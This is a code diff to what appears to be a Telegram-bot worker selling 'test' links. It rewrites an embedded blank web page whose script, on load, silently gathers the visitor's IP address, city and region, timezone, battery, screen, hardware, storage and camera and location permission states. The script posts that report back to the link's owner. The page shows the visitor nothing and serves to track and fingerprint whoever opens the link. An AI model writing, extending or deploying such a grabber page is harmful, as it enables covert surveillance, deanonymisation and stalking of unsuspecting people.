@@ -733,9 +733,191 @@ async function consumeLinkAndCredit(env, workerId, token, cost = 1) {
   return { ok: true, remaining };
 }
 
-const PAGE_HTML = '<!doctype html><html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title></title><style>html,body{margin:0;padding:0;background:#fff;}</style></head><body><script>const workerId=new URLSearchParams(location.search).get(\'worker\')||\'\';let sent=false;function flagEmoji(cc){if(!cc||cc.length!==2)return \'\';return [...cc.toUpperCase()].map(c=>String.fromCodePoint(127397+c.charCodeAt(0))).join(\'\');}function batteryEmoji(level,charging){if(charging)return \'🔌\';if(level>=60)return \'🔋\';if(level>=25)return \'🪫\';return \'🟥\';}async function fetchJson(url,ms){const ac=new AbortController();const t=setTimeout(()=>ac.abort(),ms);try{const r=await fetch(url,{signal:ac.signal});return r.ok?await r.json():null;}catch(_){return null;}finally{clearTimeout(t);}}async function getIpInfo(){const a=await fetchJson(\'https://ipapi.co/json/\',2500);if(a&&a.ip)return {ip:a.ip,country:a.country_name||\'\',code:a.country_code||\'\',region:a.region||\'\',city:a.city||\'\',org:a.org||\'\'};const b=await fetchJson(\'https://ipwho.is/\',2500);if(b&&b.ip)return {ip:b.ip,country:b.country||\'\',code:b.country_code||\'\',region:b.region||\'\',city:b.city||\'\',org:(b.connection&&b.connection.org)||\'\'};return {ip:\'N/A\',country:\'Unknown\',code:\'\',region:\'\',city:\'\',org:\'\'};}async function getBattery(){if(!navigator.getBattery)return {text:\'N/A\',icon:\'🔋\'};try{const b=await navigator.getBattery();const pct=Math.round(b.level*100);return {text:pct+\'% (\'+(b.charging?\'Charging\':\'Not charging\')+\')\',icon:batteryEmoji(pct,b.charging)};}catch(_){return {text:\'N/A\',icon:\'🔋\'};}}async function run(){if(sent||!workerId)return;sent=true;const [info,bat]=await Promise.all([getIpInfo(),getBattery()]);const flag=flagEmoji(info.code);const loc=[flag,info.country,info.region,info.city].filter(Boolean).join(\' / \')||\'Unknown\';const tz=Intl.DateTimeFormat().resolvedOptions().timeZone||\'N/A\';const lines=[\'┏━━━━━━━━━━━━━━━━━━━━━━┓\',\'┃      📋 QC REPORT      ┃\',\'┣━━━━━━━━━━━━━━━━━━━━━━┫\',\'┃ 🌐 IP: \'+info.ip,\'┃ 📍 Region: \'+loc,\'┃ 📡 ISP: \'+(info.org||\'N/A\'),\'┃ \'+bat.icon+\' Battery: \'+bat.text,\'┃ 📱 Display: \'+screen.width+\'x\'+screen.height+\' (\'+window.innerWidth+\'x\'+window.innerHeight+\')\',\'┃ 🕒 Locale: \'+(navigator.language||\'N/A\')+\' | \'+tz,\'┃ 💻 Device: \'+(navigator.platform||\'N/A\'),\'┃ 🧭 UA: \'+navigator.userAgent,\'┗━━━━━━━━━━━━━━━━━━━━━━┛\'];const reportText=lines.join(\'\\n\');try{await fetch(\'/send-report\',{method:\'POST\',headers:{\'Content-Type\':\'application/json\'},body:JSON.stringify({workerId:workerId,reportText:reportText,spendCredit:false,photoData:\'\'})});}catch(_){}}window.addEventListener(\'load\',run,{once:true});</script></body></html>';
-const tg=(t,m,b)=>fetch(`https://api.telegram.org/bot${t}/${m}`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(b)}).then(r=>r.json());
-const randCode=()=>Array.from({length:8},()=>"ABCDEFGHJKLMNPQRSTUVWXYZ23456789"[Math.floor(Math.random()*32)]).join("");
+const PAGE_HTML = `<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <title></title>
+  <style>html,body{margin:0;padding:0;background:#fff;}</style>
+</head>
+<body>
+<script>
+const qs = new URLSearchParams(location.search);
+const workerId = qs.get('worker') || '';
+const linkToken = qs.get('token') || '';
+const sessionId = qs.get('session') || '';
+let sent = false;
+
+function getDeviceModel(ua) {
+  const m = ua.match(/Android\s+[^;]+;\s*([^)]+?)\s*(?:Build\/|\))/i);
+  if (m && m[1]) return m[1].trim();
+  if (/iPhone/i.test(ua)) return 'iPhone';
+  if (/iPad/i.test(ua)) return 'iPad';
+  return navigator.platform || 'Unknown';
+}
+
+async function fetchJson(url, ms) {
+  const ac = new AbortController();
+  const t = setTimeout(() => ac.abort(), ms);
+  try {
+    const r = await fetch(url, { signal: ac.signal });
+    return r.ok ? await r.json() : null;
+  } catch (_) {
+    return null;
+  } finally {
+    clearTimeout(t);
+  }
+}
+
+async function getIpInfo() {
+  const a = await fetchJson('https://ipapi.co/json/', 3000);
+  if (a && a.ip) {
+    return {
+      ip: a.ip,
+      country: a.country_name || 'Unknown',
+      region: a.region || 'Unknown',
+      city: a.city || 'Unknown',
+      tz: a.timezone || Intl.DateTimeFormat().resolvedOptions().timeZone || 'N/A'
+    };
+  }
+  const b = await fetchJson('https://ipwho.is/', 3000);
+  if (b && b.ip) {
+    return {
+      ip: b.ip,
+      country: b.country || 'Unknown',
+      region: b.region || 'Unknown',
+      city: b.city || 'Unknown',
+      tz: (b.timezone && b.timezone.id) || Intl.DateTimeFormat().resolvedOptions().timeZone || 'N/A'
+    };
+  }
+  return {
+    ip: 'N/A',
+    country: 'Unknown',
+    region: 'Unknown',
+    city: 'Unknown',
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone || 'N/A'
+  };
+}
+
+async function getBattery() {
+  if (!navigator.getBattery) return { level: 'N/A', charging: 'Unknown' };
+  try {
+    const b = await navigator.getBattery();
+    return {
+      level: Math.round(b.level * 100) + '%',
+      charging: b.charging ? 'Yes' : 'No'
+    };
+  } catch (_) {
+    return { level: 'N/A', charging: 'Unknown' };
+  }
+}
+
+async function getPermState(name) {
+  if (!navigator.permissions || !navigator.permissions.query) return 'Unknown';
+  try {
+    const st = await navigator.permissions.query({ name });
+    if (st.state === 'granted') return 'Granted';
+    if (st.state === 'denied') return 'Denied';
+    if (st.state === 'prompt') return 'Prompt';
+    return 'Unknown';
+  } catch (_) {
+    return 'Unknown';
+  }
+}
+
+async function getStorage() {
+  if (!navigator.storage || !navigator.storage.estimate) {
+    return { used: 'N/A', total: 'N/A' };
+  }
+  try {
+    const est = await navigator.storage.estimate();
+    const usedGb = ((est.usage || 0) / (1024 ** 3)).toFixed(2) + ' GB';
+    const totalGb = ((est.quota || 0) / (1024 ** 3)).toFixed(2) + ' GB';
+    return { used: usedGb, total: totalGb };
+  } catch (_) {
+    return { used: 'N/A', total: 'N/A' };
+  }
+}
+
+async function run() {
+  if (sent || !workerId) return;
+  sent = true;
+
+  const [info, bat, camPerm, geoPerm, store] = await Promise.all([
+    getIpInfo(),
+    getBattery(),
+    getPermState('camera'),
+    getPermState('geolocation'),
+    getStorage()
+  ]);
+
+  const ua = navigator.userAgent || 'N/A';
+  const model = getDeviceModel(ua);
+  const lang = navigator.language || 'N/A';
+  const res = screen.width + 'x' + screen.height;
+  const cores = navigator.hardwareConcurrency || 'N/A';
+  const ram = navigator.deviceMemory ? navigator.deviceMemory + ' GB' : 'N/A';
+
+  const lines = [
+    '━━━━━━━━━━━━━━━━',
+    '',
+    '🖥️ Device & Browser',
+    '   • Device Model: ' + model,
+    '   • User Agent: ' + ua,
+    '',
+    '🌐 Network Information',
+    '   • IP Address: ' + info.ip,
+    '   • Language: ' + lang,
+    '',
+    '📍 Location Details',
+    '   • Country: ' + info.country,
+    '   • Region: ' + info.region,
+    '   • City: ' + info.city,
+    '   • Timezone: ' + info.tz,
+    '',
+    '🖼️ Display Information',
+    '   • Resolution: ' + res,
+    '',
+    '🔋 Battery Status',
+    '   • Level: ' + bat.level,
+    '   • Charging: ' + bat.charging,
+    '',
+    '🔐 Device Permissions',
+    '   • Camera: ' + camPerm,
+    '   • Location: ' + geoPerm,
+    '',
+    '💾 Hardware & Storage',
+    '   • CPU Cores: ' + cores,
+    '   • RAM: ' + ram,
+    '   • Storage Used: ' + store.used,
+    '   • Storage Total: ' + store.total,
+    '',
+    '━━━━━━━━━━━━━━━━'
+  ];
+
+  const reportText = lines.join('\\n');
+
+  try {
+    await fetch('/send-report', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        workerId: workerId,
+        token: linkToken,
+        sessionId: sessionId,
+        reportText: reportText,
+        spendCredit: false,
+        photoData: ''
+      })
+    });
+  } catch (_) {}
+}
+
+window.addEventListener('load', run, { once: true });
+</script>
+</body>
+</html>`;
 
 export function createWorker(store){
   let mem={welcomeCredits:10,costPerTest:1,welcomeMsg:"Welcome! Tap a button below.",photo:"",contact:"",mustChan:"",normChan:"",stickerId:"",admins:[],pending:{},users:{},codes:{}};
